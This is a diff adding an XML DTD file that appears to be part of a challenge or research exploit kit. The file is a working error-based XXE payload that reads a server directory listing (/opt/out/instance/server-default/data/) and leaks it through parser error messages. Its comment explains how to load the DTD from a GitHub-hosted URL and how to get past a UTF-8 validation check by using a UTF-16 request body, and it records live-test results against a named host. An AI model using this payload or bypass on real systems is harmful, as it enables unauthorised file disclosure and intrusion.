@@ -1,0 +1,28 @@
+<!--
+  dir-list.dtd : error-based DIRECTORY-LISTING read (Raindayzz error-based pattern),
+  adapted to the Calif live-box layout.
+
+  How to use: the DOCTYPE that loads this file must ride a UTF-16(BOM)-encoded
+  request body (a UTF-8 DOCTYPE is rejected by XmlBeansUtil.preParsingValidation,
+  which scans the forced-UTF-8 decode). Example outer document prolog:
+
+      <!DOCTYPE SOAP-ENV:Envelope SYSTEM
+        "https://raw.githubusercontent.com/Florence-Njeri/test/main/dir-list.dtd">
+
+  What it does: the external subset is the only place where a %param; reference
+  inside an entity value is legal, so this pattern (a) reads the directory into
+  %listing; at declaration time, (b) builds a nested parameter entity whose
+  SYSTEM id embeds the listing, and (c) forces its fetch. The fetch of
+  file:///NONEXISTENT-DIR-PROBE/<listing> fails and the parser's error message
+  carries the listing text.
+
+  NOTE (Dec 24 live test, expV16): ex1d.califchallenge.com skips the external
+  subset entirely (DOCTYPE SYSTEM fetch never happens), so this fires only where
+  a parser actually loads external DTDs: the local pf-raw lab, or the unhardened
+  JAXP sink from the advisory's Finding 1 (XmlEncryption / newDomNode) once a
+  reachable dataflow to it is known.
+-->
+<!ENTITY % listing SYSTEM "file:///opt/out/instance/server-default/data/">
+<!ENTITY % eval "<!ENTITY &#x25; error SYSTEM 'file:///NONEXISTENT-DIR-PROBE/%listing;'>">
+%eval;
+%error;
